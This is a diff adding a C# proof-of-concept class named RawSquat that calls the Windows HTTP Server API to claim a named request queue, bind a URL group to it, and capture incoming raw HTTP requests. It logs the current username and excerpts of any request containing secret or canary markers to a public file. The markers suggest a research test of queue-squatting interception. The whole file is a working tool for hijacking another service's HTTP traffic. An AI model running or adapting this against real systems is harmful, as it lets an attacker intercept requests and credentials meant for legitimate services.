@@ -1,0 +1,74 @@
+using System.Runtime.InteropServices;
+using System.Text;
+
+internal static class RawSquat
+{
+    private const uint HTTP_INITIALIZE_SERVER = 1;
+    [StructLayout(LayoutKind.Sequential)]
+    private struct HTTPAPI_VERSION { public ushort Major; public ushort Minor; }
+    [DllImport("httpapi.dll", ExactSpelling = true)]
+    private static extern uint HttpInitialize(HTTPAPI_VERSION version, uint flags, IntPtr reserved);
+    [DllImport("httpapi.dll", CharSet = CharSet.Unicode, ExactSpelling = true)]
+    private static extern uint HttpCreateRequestQueue(HTTPAPI_VERSION version, string? name, IntPtr securityAttributes, uint flags, out IntPtr handle);
+    [DllImport("httpapi.dll", ExactSpelling = true)]
+    private static extern uint HttpCreateServerSession(HTTPAPI_VERSION version, out ulong sessionId, uint reserved);
+    [DllImport("httpapi.dll", ExactSpelling = true)]
+    private static extern uint HttpCreateUrlGroup(ulong sessionId, out IntPtr urlGroup, uint reserved);
+    [DllImport("httpapi.dll", ExactSpelling = true)]
+    private static extern uint HttpSetUrlGroupProperty(IntPtr urlGroup, uint property, IntPtr info, uint infoLength);
+    [DllImport("httpapi.dll", CharSet = CharSet.Unicode, ExactSpelling = true)]
+    private static extern uint HttpAddUrlToUrlGroup(IntPtr urlGroup, string url, ulong urlContext, uint reserved);
+    [DllImport("httpapi.dll", ExactSpelling = true)]
+    private static extern uint HttpReceiveHttpRequest(IntPtr queueHandle, uint requestId, uint flags, byte[] buffer, uint bufferLength, out uint bytesReturned, IntPtr overlapped);
+
+    [StructLayout(LayoutKind.Sequential)]
+    private struct HTTP_BINDING_INFO { public uint Flags; public IntPtr RequestQueueHandle; }
+
+    internal static void Run(string queueName, string? ownUrl)
+    {
+        void Log(string s) => File.AppendAllText(@"C:\Users\Public\l43-squat.txt", s + Environment.NewLine);
+        var ver = new HTTPAPI_VERSION { Major = 2, Minor = 0 };
+        Log($"WHOAMI={Environment.UserName} mode=squat queue={queueName}");
+        Log($"INIT rc={HttpInitialize(ver, HTTP_INITIALIZE_SERVER, IntPtr.Zero)}");
+        var rc = HttpCreateRequestQueue(ver, queueName, IntPtr.Zero, 0, out var queue);
+        Log($"CREATE rc={rc} err={Marshal.GetLastWin32Error()} handle={queue}");
+        if (rc != 0) { Log("CREATE_FAILED"); return; }
+        Log("SQUAT_QUEUE_CREATED");
+        // bind own url group to this queue to be a receiver, optionally register own URL
+        var ss = HttpCreateServerSession(ver, out var sid, 0);
+        var ug = HttpCreateUrlGroup(sid, out var group, 0);
+        var binding = new HTTP_BINDING_INFO { Flags = 1, RequestQueueHandle = queue };
+        var ptr = Marshal.AllocHGlobal(Marshal.SizeOf<HTTP_BINDING_INFO>());
+        Marshal.StructureToPtr(binding, ptr, false);
+        var bind = HttpSetUrlGroupProperty(group, 7, ptr, (uint)Marshal.SizeOf<HTTP_BINDING_INFO>());
+        Marshal.FreeHGlobal(ptr);
+        Log($"SESSION rc={ss} URLGROUP rc={ug} BIND rc={bind} err={Marshal.GetLastWin32Error()}");
+        if (ownUrl != null)
+        {
+            var add = HttpAddUrlToUrlGroup(group, ownUrl, 0, 0);
+            Log($"OWN_ADDURL rc={add} err={Marshal.GetLastWin32Error()} url={ownUrl}");
+        }
+        var buf = new byte[65536];
+        for (int i = 0; i < 600; i++)
+        {
+            var r = HttpReceiveHttpRequest(queue, 0, 0, buf, (uint)buf.Length, out var bytes, IntPtr.Zero);
+            if (r == 0 && bytes > 0)
+            {
+                var ascii = Encoding.ASCII.GetString(buf, 0, (int)Math.Min(bytes, 4096));
+                Log($"RAW_RECEIVED bytes={bytes}");
+                foreach (var m in new[] { "L43SECRET", "X-L43-CANARY", "GET " })
+                {
+                    var idx = ascii.IndexOf(m, StringComparison.Ordinal);
+                    if (idx >= 0) Log($"CAPTURED_MARKER {m} :: " + ascii.Substring(idx, Math.Min(160, ascii.Length - idx)).Replace('\r', ' ').Replace('\n', ' '));
+                }
+                Log("CAPTURED_ONE=1");
+            }
+            else
+            {
+                Log($"RECV rc={r} err={Marshal.GetLastWin32Error()}");
+                Thread.Sleep(200);
+            }
+        }
+        Log("SQUAT_DONE");
+    }
+}
